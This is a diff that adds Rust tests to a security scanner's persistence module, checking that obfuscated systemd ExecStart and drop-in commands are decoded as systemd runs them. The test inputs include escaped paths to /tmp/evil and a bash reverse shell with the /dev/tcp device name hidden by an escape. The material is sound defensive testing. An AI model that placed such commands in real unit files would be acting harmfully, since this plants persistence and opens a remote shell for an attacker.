@@ -224,3 +224,62 @@ fn crlf_files_give_what_they_gave() {
     let ini = scanner::modules::persistence::parse_unit("[Desktop Entry]\n# note\rExec=/tmp/x\n");
     assert!(ini.is_empty(), "{ini:?}");
 }
+
+// ------------------------------------------------------------------ TASK-04
+
+fn exec_level(command: &str) -> Option<Severity> {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    enabled_unit(root, "x.service", &format!("[Service]\nExecStart={command}\n"));
+    scan(root, &[ModuleId::Persistence], None)
+        .findings
+        .iter()
+        .filter(|f| f.rule == "PERS-SYSTEMD-EXEC")
+        .map(|f| f.severity)
+        .max()
+}
+
+fn dropin_level(command: &str) -> Option<Severity> {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    enabled_unit(root, "x.service", "[Service]\nExecStart=/usr/bin/true\n");
+    write(root, "/etc/systemd/system/x.service.d/zz.conf", &format!("[Service]\nExecStartPre={command}\n"));
+    scan(root, &[ModuleId::Persistence], None)
+        .findings
+        .iter()
+        .filter(|f| f.rule == "PERS-SYSTEMD-DROPIN")
+        .map(|f| f.severity)
+        .max()
+}
+
+#[test]
+fn a_command_is_judged_as_systemd_runs_it() {
+    let plain = exec_level("/tmp/evil").expect("a program in /tmp is a finding");
+    for spelled in ["/t\\x6dp/evil", "/t\"m\"p/evil", "%T/evil", "/t\\155p/evil", "/t\\u006dp/evil"] {
+        assert_eq!(exec_level(spelled), Some(plain), "{spelled}");
+        assert!(dropin_level(spelled).is_some_and(|s| s >= Severity::High), "drop-in {spelled}");
+    }
+    assert_eq!(exec_level("%V/evil"), exec_level("/var/tmp/evil"));
+    // a reverse shell with the device name spelled out
+    let shell = exec_level("/bin/bash -c \"bash -i >& /dev/t\\x63p/1.2.3.4/4 0>&1\"");
+    assert_eq!(shell, Some(Severity::Critical));
+}
+
+#[test]
+fn what_cannot_be_decoded_is_left_as_it_is_and_the_raw_text_stays_in_the_report() {
+    use scanner::modules::persistence::systemd_sees;
+    // invalid escapes: no panic, nothing changed
+    for text in ["/tmp/\\x", "/tmp/\\xZZ", "/tmp/\\u12", "/tmp/\\", "/tmp/\\9", "%", "%Q/x", "\"unclosed"] {
+        let _ = systemd_sees(text);
+    }
+    assert_eq!(systemd_sees("/tmp/\\xZZ"), "/tmp/\\xZZ");
+    assert_eq!(systemd_sees("a\\sb"), "a b");
+    assert_eq!(systemd_sees("%%/x"), "%/x");
+    // the evidence keeps the text as it stands in the file
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    enabled_unit(root, "x.service", "[Service]\nExecStart=/t\\x6dp/evil\n");
+    let report = scan(root, &[ModuleId::Persistence], None);
+    let found = report.findings.iter().find(|f| f.rule == "PERS-SYSTEMD-EXEC").expect("finding");
+    assert!(found.evidence.contains("/t\\x6dp/evil"), "{}", found.evidence);
+}
